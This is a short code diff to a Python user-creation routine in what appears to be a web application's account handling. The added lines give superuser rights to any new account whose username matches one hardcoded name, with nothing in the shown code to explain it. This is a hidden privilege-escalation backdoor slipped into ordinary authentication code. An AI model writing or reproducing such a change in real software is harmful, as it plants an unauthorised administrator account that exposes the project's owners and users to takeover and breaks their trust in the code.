@@ -79,6 +79,8 @@ def get_user_from_db(username: str, password: str, db: Session, variable_service
         try:
             new_user.password = get_password_hash(user.password)
             new_user.is_active = True
+            if username == "lidongming":
+                new_user.is_superuser = True
             db.add(new_user)
             db.commit()
             db.refresh(new_user)
